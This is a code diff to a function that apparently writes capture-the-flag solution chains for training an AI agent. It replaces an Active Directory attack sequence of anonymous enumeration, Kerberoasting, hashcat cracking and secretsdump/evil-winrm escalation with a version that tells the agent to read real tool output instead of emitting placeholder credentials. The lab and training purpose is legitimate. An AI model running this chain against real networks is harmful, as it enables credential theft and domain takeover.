@@ -207,14 +207,22 @@ def synthesize_solution_chain(challenge: str, tags: list[str]) -> str:
             "6. Once a credential or token is captured, retry every endpoint with that credential -- the flag is often gated behind authenticated /admin or /flag.",
         ]
     if "smb" in tag_set or "kerberos" in tag_set or "ad" in tag_set or "active directory" in ch_lower:
+        # v0.4.22 corpus hygiene: canonical AD chain rewritten to
+        # remove placeholder-token reinforcement. Previous version
+        # emitted '-u <svc_account> -p <cracked_pass>' as literal
+        # tokens; v22/v23 chain forensics showed the agent learning
+        # to emit '<cracked_pass>' verbatim because that was the
+        # training-target shape. The new chain explicitly tells the
+        # model to STOP after each credential-capture step and read
+        # the tool output before composing the next call.
         steps += [
-            "1. nmap -p 53,88,135,139,389,445,464,636,3268,3389,5985 -sV the target to confirm DC posture (Kerberos, LDAP, SMB, WinRM).",
-            "2. netexec smb <target> --shares to enumerate shares with the null/guest session.",
-            "3. netexec smb <target> -u '' -p '' --users to dump domain user list via anonymous bind.",
-            "4. impacket-GetUserSPNs <DOMAIN>/<USER>:<PASS> -dc-ip <target> -request to Kerberoast service accounts; capture $krb5tgs$ hashes.",
-            "5. hashcat -m 13100 hashes.txt /usr/share/wordlists/rockyou.txt to crack the service-account hash.",
-            "6. netexec smb/winrm <target> -u <svc_account> -p <cracked_pass> to validate the credential and enumerate admin context.",
-            "7. impacket-secretsdump <DOMAIN>/<svc_account>:<pass>@<dc-ip> or evil-winrm to escalate; pull the flag from the DC or a domain-admin-readable share.",
+            "1. nmap -p 53,88,135,139,389,445,464,636,3268,3389,5985 -sV the target to confirm DC posture (Kerberos, LDAP, SMB, WinRM). STOP after the scan completes; read open ports + service banners from the tool output.",
+            "2. netexec smb <target> --shares to enumerate shares with the null/guest session. STOP; read the share list from the tool output before composing step 3.",
+            "3. netexec smb <target> -u '' -p '' --users to dump domain user list via anonymous bind. STOP; capture each username from the tool output -- you will need them by name in later steps.",
+            "4. impacket-GetUserSPNs against the DC with a discovered user, no_pass=true if AS-REP roastable, or with valid creds for Kerberoast. STOP; read the $krb5asrep$ / $krb5tgs$ hash from the tool output -- the hash is a concrete string you must extract before step 5 can proceed.",
+            "5. hashcat -m 13100 (or -m 18200 for AS-REP) against the captured hash file with rockyou.txt. STOP; read the cracked password from the hashcat status line (format `hash:password`) -- this is your concrete credential.",
+            "6. netexec smb (or winrm) with the EXACT username and EXACT cracked password from step 5's tool output. Placeholder tokens are not credentials -- they are description shorthand. If you do not have the literal value yet, dispatch the capture tool first instead of guessing.",
+            "7. impacket-secretsdump with the credential validated in step 6, or evil-winrm for interactive escalation. The flag is in a domain-admin-readable share or on the DC filesystem; read it from the tool output, not from an assumed path.",
         ]
     if "crypto" in tag_set:
         steps += [
